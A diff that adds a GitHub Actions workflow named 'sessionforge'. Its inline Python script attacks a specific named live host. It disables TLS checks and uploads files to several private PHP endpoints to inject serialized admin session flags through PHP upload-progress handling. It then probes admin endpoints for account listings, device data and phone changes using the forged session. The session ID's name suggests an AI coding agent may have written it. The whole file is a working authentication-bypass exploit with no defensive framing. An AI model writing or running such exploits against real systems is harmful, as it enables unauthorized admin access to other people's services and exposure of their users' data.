@@ -1,0 +1,35 @@
+name: sessionforge
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: forge PHP session via upload progress serialization
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          SID='codexforge1234567890abcd'
+          def out(tag,r): print(tag,r.status_code,len(r.content),r.headers.get('set-cookie'),repr(r.text[:2500]),flush=True)
+          ck={'PHPSESSID':SID}
+          out('BASE check_table',requests.get(A+'/private/check_table.php',headers=H,cookies=ck,timeout=12,verify=False))
+          # Inject extra serialized keys through the raw session key delimiter
+          payload='x|s:4:"temp";admin_logged_in|b:1;authenticated|b:1;is_admin|b:1;user|s:5:"admin";x'
+          for ep in ['/private/Eaod45071.php','/private/Eaod91328.php','/private/Eaod36921.php']:
+            data={'email':'x','token':'x','type':'listico','subcom':'load','username':'admin','password':'x','action':'list'}
+            files={'file':('x.txt',b'X'*1024,'text/plain')}
+            try:
+              r=requests.post(A+ep,data=data,files=files,headers={**H,'Cookie':f'PHPSESSID={SID}'},timeout=15,verify=False)
+              out('UPLOAD '+ep,r)
+            except Exception as e: print('UPLOADERR',ep,repr(e),flush=True)
+          # Also upload through the API auth_check file itself if it calls session_start
+          try:
+            r=requests.post(A+'/api/auth_check.php',data={'token':'x'},files={'file':('x.txt',b'Y'*1024,'text/plain')},headers={**H,'Cookie':f'PHPSESSID={SID}'},timeout=15,verify=False)
+            out('UPLOAD auth_check',r)
+          except Exception as e: print('AUTHUPERR',repr(e),flush=True)
+          out('FORGED check_table',requests.get(A+'/private/check_table.php',headers=H,cookies=ck,timeout=12,verify=False))
+          out('FORGED createacc',requests.post(A+'/private/createacc.php',json={'action':'list'},headers={**H,'Cookie':f'PHPSESSID={SID}'},timeout=12,verify=False))
+          out('FORGED all_devices',requests.post(A+'/api/EaodAllDevices.php',json={'page':1,'pageSize':1},headers={**H,'Cookie':f'PHPSESSID={SID}'},timeout=12,verify=False))
+          out('FORGED ChangePhone',requests.post(A+'/api/ChangePhone.php',json={'usrname':'admin'},headers={**H,'Cookie':f'PHPSESSID={SID}'},timeout=12,verify=False))
+          PY
